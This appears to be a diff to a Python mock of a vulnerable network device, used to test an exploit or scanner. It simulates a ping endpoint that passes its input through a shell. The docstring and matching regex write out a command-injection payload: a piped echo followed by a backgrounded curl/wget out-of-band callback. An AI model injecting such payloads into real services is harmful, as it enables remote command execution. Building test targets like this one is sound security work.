@@ -14,7 +14,7 @@ Reply:    same 32-byte header (length of the answer) | answer text 00
   get:/lhn/public/network/ping/<p1>/<p2>/[...]  → ping answer
 
 vuln:    the ping command line is "run through a shell". For
-             p2 = |echo NOCTIS$((<A>+<B>))[; u=$(printf '<url>'); curl ... $u || wget ... $u] #
+             p2 = |echo NOCTIS$((<A>+<B>))[; u=$(printf '<url>'); (curl ... $u || wget ... $u) >&- 2>&- &] #
          the answer carries NOCTIS<A+B> (HYDRA_OUT=stdout, default) and, when
          the curl part is present, the mock fetches the printf-decoded URL
          itself (the OOB callback). HYDRA_OUT=blind: the answer carries only
@@ -27,7 +27,9 @@ patched: same login and parameter handling, but a target that is not a plain
          host name / IPv4 address is refused ("invalid parameter"): nothing is
          run, no callback.
 Logins with a client version older than the server's (9.0.0) get
-"FAILED: Client version too old".
+"FAILED: Client version too old". HYDRA_LOGIN_EXACT=<x.y.z> accepts only that
+client version (an 8.x service refusing the 9.5.0 login: exercises the 8.5.0
+login retry).
 """
 import os
 import re
@@ -42,11 +44,12 @@ PORT = int(os.environ.get("HYDRA_PORT", "13838"))
 OUT = os.environ.get("HYDRA_OUT", "stdout")  # stdout | blind
 PARAMS = int(os.environ.get("HYDRA_PARAMS", "4"))
 DELAY = int(os.environ.get("HYDRA_DELAY_MS", "0")) / 1000.0
+LOGIN_EXACT = os.environ.get("HYDRA_LOGIN_EXACT", "")
 
 LOGIN_RE = re.compile(r'^login:/global\$agent/L0CAlu53R/Version "([0-9]+)\.([0-9]+)\.([0-9]+)"$')
 CMD_RE = re.compile(
     r"^\|echo NOCTIS\$\(\(([0-9]{1,7})\+([0-9]{1,7})\)\)"
-    r"(?:; u=\$\(printf '([A-Za-z0-9.\\_-]{1,300})'\); curl -s -m 5 \$u \|\| wget -q -T 5 -t 1 -O- \$u)? #$"
+    r"(?:; u=\$\(printf '([A-Za-z0-9.\\_-]{1,300})'\); \(curl -s -m 5 \$u \|\| wget -q -T 5 -t 1 -O- \$u\) >&- 2>&- &)? #$"
 )
 PLAIN_TARGET = re.compile(r"^[A-Za-z0-9.-]{1,253}$")
 
@@ -114,7 +117,9 @@ def handle(conn):
                 return
             m = LOGIN_RE.match(req)
             if m:
-                if tuple(int(g) for g in m.groups()) < (9, 0, 0):
+                if LOGIN_EXACT and ".".join(m.groups()) != LOGIN_EXACT:
+                    reply(conn, "FAILED: Login failed, client version mismatch")
+                elif not LOGIN_EXACT and tuple(int(g) for g in m.groups()) < (9, 0, 0):
                     reply(conn, "FAILED: Client version too old")
                 else:
                     logged_in = True
